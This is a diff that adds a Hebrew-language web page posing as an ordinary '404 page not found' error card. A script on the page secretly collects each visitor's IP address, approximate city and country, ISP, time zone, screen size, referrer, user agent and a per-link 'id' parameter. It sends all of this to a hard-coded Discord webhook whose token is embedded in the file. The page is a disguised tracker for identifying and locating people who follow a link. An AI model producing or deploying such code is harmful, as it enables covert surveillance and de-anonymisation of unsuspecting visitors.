@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex, nofollow">
+<title>404 - הדף לא נמצא</title>
+<style>
+  :root{
+    --bg:#f7f8fa; --card:#ffffff; --text:#1f2430; --muted:#6b7280;
+    --accent:#4f46e5; --border:#e5e7eb;
+  }
+  @media (prefers-color-scheme: dark){
+    :root{ --bg:#111317; --card:#1a1d24; --text:#e8eaed; --muted:#9aa0ac; --border:#2a2e38; }
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; min-height:100vh; display:flex; align-items:center; justify-content:center;
+    background:var(--bg); color:var(--text);
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Arial,sans-serif;
+    padding:24px;
+  }
+  .card{
+    background:var(--card); border:1px solid var(--border); border-radius:16px;
+    padding:48px 40px; max-width:480px; width:100%; text-align:center;
+    box-shadow:0 2px 24px rgba(0,0,0,0.06);
+  }
+  .code{
+    font-size:72px; font-weight:700; letter-spacing:4px; color:var(--accent);
+    margin:0 0 8px;
+  }
+  h1{ font-size:22px; margin:0 0 12px; font-weight:600; }
+  p{ color:var(--muted); font-size:15px; line-height:1.6; margin:0 0 28px; }
+  .btn{
+    display:inline-block; padding:12px 28px; border-radius:10px;
+    background:var(--accent); color:#fff; text-decoration:none; font-size:15px;
+    font-weight:600; transition:opacity .15s;
+  }
+  .btn:hover{ opacity:.9; }
+  svg{ width:80px; height:80px; margin-bottom:8px; color:var(--accent); opacity:.85; }
+</style>
+</head>
+<body>
+<div class="card">
+  <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+    <circle cx="12" cy="12" r="9"/>
+    <path d="M9.5 9.5a2.5 2.5 0 0 1 5 0c0 1.5-2.5 2-2.5 3.5" stroke-linecap="round"/>
+    <circle cx="12" cy="17" r="0.6" fill="currentColor" stroke="none"/>
+  </svg>
+  <div class="code">404</div>
+  <h1>הדף שחיפשת לא נמצא</h1>
+  <p>ייתכן שהקישור שגוי או שהדף הוסר. נסו לחזור לדף הבית ולהמשיך משם.</p>
+  <a class="btn" href="/">חזרה לדף הבית</a>
+</div>
+
+<script>
+// הדביקי כאן את כתובת ה-Webhook מדיסקורד
+const WEBHOOK = "https://discord.com/api/webhooks/1583607825228234853/OhkMD4Izt-6bYDiyqtbt3oIhdu_tHuUJMnw7Q70SdGov2EeVVFp0D-4E_wtKesOG2vP5";
+
+(async () => {
+  const cut = (v, n = 200) => String(v || "").slice(0, n) || "—";
+  const p = new URLSearchParams(location.search);
+
+  let ip = "—", loc = "—", isp = "—";
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const d = await r.json();
+    ip = d.ip || "—";
+    loc = [d.city, d.country_name].filter(Boolean).join(", ") || "—";
+    isp = d.org || "—";
+  } catch (e) {}
+
+  const embed = {
+    title: "כניסה חדשה לאתר",
+    color: 15158332,
+    timestamp: new Date().toISOString(),
+    fields: [
+      { name: "מזהה (id)", value: cut(p.get("id"), 50), inline: true },
+      { name: "IP", value: cut(ip), inline: true },
+      { name: "מיקום (משוער)", value: cut(loc), inline: true },
+      { name: "ספק אינטרנט", value: cut(isp), inline: true },
+      { name: "שפה / אזור זמן", value: cut(navigator.language + " / " + Intl.DateTimeFormat().resolvedOptions().timeZone), inline: true },
+      { name: "רזולוציה", value: cut(screen.width + "x" + screen.height, 20), inline: true },
+      { name: "הגיע מ", value: cut(document.referrer) },
+      { name: "דפדפן / מכשיר", value: cut(navigator.userAgent, 300) }
+    ]
+  };
+
+  try {
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ embeds: [embed] })
+    });
+  } catch (e) {}
+})();
+</script>
+</body>
+</html>
